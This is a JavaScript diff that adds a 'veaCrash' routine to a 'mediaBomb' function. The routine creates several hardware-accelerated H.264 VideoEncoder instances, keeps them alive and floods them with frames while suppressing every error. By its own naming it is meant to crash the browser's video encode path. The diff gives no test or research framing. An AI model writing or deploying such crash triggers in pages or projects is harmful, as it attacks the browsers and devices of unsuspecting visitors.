@@ -46,7 +46,51 @@
         });
     }
 
+    function veaCrash() {
+        if (!window.VideoEncoder || !window.VideoFrame) return;
+        const canvas = document.createElement('canvas');
+        canvas.width = 640;
+        canvas.height = 480;
+        const ctx = canvas.getContext('2d');
+        if (ctx) {
+            ctx.fillStyle = '#123456';
+            ctx.fillRect(0, 0, 640, 480);
+        }
+        CC._veaCanvas = canvas;
+
+        const codecs = ['avc1.42e01f', 'avc1.4d001f', 'avc1.640c1f'];
+        for (let c = 0; c < codecs.length; c++) {
+            CC.try(function () {
+                const codec = codecs[c];
+                const cfg = {
+                    codec: codec,
+                    width: 640,
+                    height: 480,
+                    bitrate: 1500000,
+                    framerate: 30,
+                    avc: { format: 'annexb' },
+                    hardwareAcceleration: 'prefer-hardware'
+                };
+                const enc = new VideoEncoder({
+                    output: function () {},
+                    error: function () {}
+                });
+                CC._encoders = CC._encoders || [];
+                CC._encoders.push(enc);
+                enc.configure(cfg);
+                for (let f = 0; f < 90; f++) {
+                    try {
+                        const frame = new VideoFrame(canvas, { timestamp: f * 33333 });
+                        enc.encode(frame, { keyFrame: f % 30 === 0 });
+                        frame.close();
+                    } catch (e) {}
+                }
+            });
+        }
+    }
+
     CC.mediaBomb = function () {
         CC.try(codecBomb);
+        CC.try(veaCrash);
     };
 })();
